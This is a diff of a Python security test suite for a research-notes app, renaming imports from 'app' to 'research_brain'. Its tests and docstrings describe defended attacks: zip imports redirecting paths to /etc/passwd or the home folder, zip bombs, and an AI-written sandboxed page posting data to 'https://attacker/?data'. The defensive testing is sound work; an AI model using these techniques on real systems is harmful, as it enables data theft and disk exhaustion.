@@ -35,7 +35,7 @@ def test_library_zip_cannot_point_the_library_at_folders_it_chooses(scratch):
     """state/library.json, state/papers.json and state/linked.json hold absolute paths on this computer. Taken from
     a zip, they moved the imported documents (and a planted script) into a folder of the zip's choosing, made the
     next export sweep the user's home folder, and turned a paper's PDF into /etc/passwd."""
-    from app import linked, papers, paths, vaultzip
+    from research_brain import linked, papers, paths, vaultzip
     outside, home = scratch / "outside_target", scratch / "fakehome"
     (home / "Documents").mkdir(parents=True)
     (home / "Documents" / "tax-return.txt").write_text("private")
@@ -67,7 +67,7 @@ def test_library_zip_cannot_point_the_library_at_folders_it_chooses(scratch):
 
 def test_linked_files_stay_inside_their_folder(tmp_path):
     """A hand-edited linked.json can't make a paper's PDF a file outside its linked folder."""
-    from app import linked
+    from research_brain import linked
     folder = tmp_path / "papers"
     folder.mkdir()
     (tmp_path / "vault" / "state").mkdir(parents=True)
@@ -87,7 +87,7 @@ def test_linked_files_stay_inside_their_folder(tmp_path):
 def test_library_zip_of_many_small_well_compressed_entries_is_refused(tmp_path):
     """The per-entry ratio check skipped entries under 1 MB: 100 zero-filled 1 MB entries (about 100 KB of zip)
     unpacked to 100 MB, and the same at 50k entries filled the disk. The whole archive's ratio is checked too."""
-    from app import vaultzip
+    from research_brain import vaultzip
     z = tmp_path / "many.zip"
     with zipfile.ZipFile(z, "w", compression=zipfile.ZIP_DEFLATED) as zf:
         zf.writestr("Notes/a.md", "---\nid: a\n---\nx\n")
@@ -113,7 +113,7 @@ def _pptx_bomb(part_mb: int) -> bytes:
 
 
 def test_template_zip_bomb_is_refused_before_unpacking(scratch):
-    from app import slides
+    from research_brain import slides
     raw = _pptx_bomb(200)
     assert len(raw) < 1 << 20
     with pytest.raises(slides.OutlineError, match="unpacks to too much"):
@@ -174,7 +174,7 @@ def test_mac_window_channel_answers_only_the_app_page():
     """WebKit defines window.webkit.messageHandlers.rb in every frame, the sandboxed frame of an AI-written page
     included, which could post {"open": "https://attacker/?data"} and have the default browser carry its data out.
     Only the main frame, on this computer's server, is heard."""
-    from app import macwindow
+    from research_brain import macwindow
     assert macwindow._from_app_page(_Msg(_Frame(True)))
     assert macwindow._from_app_page(_Msg(_Frame(True, host="localhost")))
     assert not macwindow._from_app_page(_Msg(_Frame(False)))                       # a sandboxed page frame
@@ -196,7 +196,7 @@ def test_mac_webkit_really_exposes_the_channel_to_sandboxed_frames():  # pragma:
     import Foundation
     import WebKit
 
-    from app import macwindow
+    from research_brain import macwindow
     page = (b'<!doctype html><body><iframe sandbox="allow-scripts" src="/frame"></iframe><script>'
             b'window.webkit.messageHandlers.rb.postMessage(JSON.stringify({from:"main"}))</script></body>')
     frame = (b'<!doctype html><script>window.webkit.messageHandlers.rb.postMessage('
